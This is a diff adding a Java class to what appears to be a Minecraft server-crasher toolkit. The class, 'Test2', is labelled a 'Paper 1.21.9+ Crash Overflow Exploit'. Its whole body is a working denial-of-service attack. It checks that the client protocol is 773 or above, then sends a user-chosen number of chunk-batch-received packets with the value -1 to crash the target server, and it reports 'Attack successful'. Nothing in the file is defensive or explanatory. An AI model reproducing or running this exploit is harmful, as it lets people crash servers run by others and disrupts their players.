@@ -1,0 +1,40 @@
+package us.whitedev.crashers.impl;
+
+import de.florianmichael.vialoadingbase.ViaLoadingBase;
+import us.whitedev.crashers.Crasher;
+import us.whitedev.protocol.packets.PacketCodec;
+import us.whitedev.protocol.packets.play.PacketServerboundChunkBatchReceived;
+import us.whitedev.utils.OptionType;
+import us.whitedev.utils.OptionUtil;
+
+import java.util.List;
+
+public class Test2 implements Crasher {
+    private static final String METHOD_NAME = "Test2";
+    private boolean enabled = false;
+
+    @Override
+    public void onMethod(String[] args) {
+        int packets = Integer.parseInt(args[2]);
+        setEnabled(true);
+        msgHelper.sendMessage("Starting crashing with &f" + getName(), true);
+
+        int protocol = ViaLoadingBase.getInstance().getTargetVersion().getVersion();
+        if (protocol >= 773) {
+            PacketCodec.sendPacket(new PacketServerboundChunkBatchReceived(-1), packets);
+            msgHelper.sendMessage("Attack &asuccessful &7finished!", true);
+        } else {
+            msgHelper.sendMessage("To use " + getName() + " you must be using &cVersion 1.21.9+ (Protocol: 773+)&7, and your current protocol is &c" + protocol, true);
+        }
+        setEnabled(false);
+    }
+
+    @Override public String getName() { return METHOD_NAME; }
+    @Override public boolean getEnabled() { return enabled; }
+    @Override public void setEnabled(boolean bool) { this.enabled = bool; }
+    @Override public String getArgsUsage() { return "packets[1000]"; }
+    @Override public String getDescription() { return "Paper 1.21.9+ Crash Overflow Exploit"; }
+    @Override public List<OptionUtil> getOptions() {
+        return List.of(new OptionUtil("Packets", OptionType.INTEGER));
+    }
+}
